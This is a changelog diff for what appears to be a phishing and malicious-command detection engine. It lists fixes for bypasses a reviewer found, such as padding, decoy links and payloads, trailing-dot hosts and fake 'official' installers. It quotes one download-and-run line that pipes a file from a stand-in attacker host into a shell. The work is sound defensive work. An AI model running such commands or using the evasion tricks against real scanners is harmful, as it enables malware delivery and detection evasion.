@@ -4,6 +4,25 @@ All notable changes to this project are documented here. The format follows [Kee
 
 ## [Unreleased]
 
+## [0.1.37] - 2026-12-17
+
+Fixes from the independent review of 0.1.36 (round 5). The reviewer reproduced bypasses of four of the 0.1.36 limit fixes, one regression and one older gap; each is reproduced in `test/limits-0.1.37.test.ts` with the reviewer's own cases.
+
+### Fixed
+
+- **Regression in 0.1.36: a device-code link lost its warning behind five other links.** 0.1.36 sent links to other sites to the full check first, so an official `microsoft.com/devicelogin` link followed by five other links was never given the sign-in analysis (0.1.35: critical 82; 0.1.36: safe 0; now critical). Every extracted link now gets the sign-in (device-code, consent) check, whatever its position.
+- **Links past the 40th.** 0.1.36 extracted 40 links, so 40 real `usps.com` links pushed a look-alike out of sight (medium 30). Up to 200 are extracted now (all get the cheap checks); a message with more is marked incomplete (`meta.incomplete`, never "safe") instead of being judged on part of it.
+- **Code relay on a brand's host: trailing dots and user content.** `sites.google.com.` (with the trailing dot that names the same host) hid the platform and dropped the warning; the platform list now ignores a trailing dot. The warning is also kept on pages anyone can publish on a brand's own host that are not hosting platforms: Google Groups, Translate proxies, Google AMP pages, Google and Microsoft help-forum threads, GitHub repositories, `t.me`, Facebook, LinkedIn, X, YouTube and Instagram posts (`BRAND_USER_CONTENT` in `src/rules/platforms.ts`). It is still dropped on the company's own pages, including `github.com/login/device` and `facebook.com/device`. An allowlist of "first-party code pages" was considered and not used: it would warn on every bank's own "enter the code we sent" page, and no list of all banks exists.
+- **"Official" downloads.** 0.1.36 still let a page on the maker's domain vouch for a file on another host unless the path was on a short list of search and redirect paths, so a forum thread, a Google AMP or Translate page, `google.com//url` or an attacker's own GitHub repository page made a fake installer low. Now the file's own address decides: a listed domain, or a file under the maker's own GitHub repository (`repos`, checked against each project's GitHub releases on 2026-12-17). `github.com` and `githubusercontent.com` are no longer "official" domains for anyone, since anyone can publish a release there. A page can vouch only in two listed cases: the maker's exact download page that hands the file to mirrors (`pages`: VideoLAN, Zoom) and a GitHub asset download started from the maker's repository page.
+- **Every command-looking line of a page is analysed.** 0.1.36 kept 200 lines and 24,000 characters, suspicious lines first, so 200 harmless lines such as "curl https://docs... | less" pushed the real line out (safe 0). Lines are now analysed in chunks of that size (lines that run what they fetch or decode first; the worst chunk counts; a critical chunk stops early); the page is already capped at 100,000 characters, which bounds the work (about 160 ms for a page made only of command lines). Lines longer than 4,000 characters are no longer dropped (padding used to hide a command line). `meta.commandLinesSkipped` is gone; `meta.commandChunks` says how many chunks were used.
+- **A listed installer next to a download written without "https://".** `curl … https://sh.rustup.rs | sh ; curl … evil.example/x.sh | sh` was "official installer, low" because the second address was not extracted. Every part of a command that downloads or pipes into a shell must now carry a listed installer's address (high, as the foreign download alone).
+- **Decoded payloads after the fifth.** The nested analysis of a decoded payload reset the shared patterns used to find the next one, so the loop started again from the first payload and used up its budget of 5 on repeats: five harmless `-EncodedCommand` payloads hid a sixth that downloads and runs (critical 95 alone, high 65 behind five decoys). The loops now use their own copy of each pattern (`matchAll`); the budget is 12, and a command with more is marked incomplete.
+
+### Changed
+
+- `scripts/check-docs.ts` also checks that README's "**Status:**" line names the package version.
+- `test/limits-0.1.36.test.ts`: the F06 test asserted `meta.commandLinesSkipped > 0` (the 0.1.36 mechanism); it now asserts that nothing is skipped and more than one chunk is used.
+
 ## [0.1.36] - 2026-12-17
 
 Fixes from the fifth review (round 5): padding and decoys at the engine's internal limits could hide the dangerous part, and a brand's domain was trusted where anyone can publish. Each item was reproduced on 0.1.35 before the fix; `test/limits-0.1.36.test.ts` pins the behaviour at each limit.
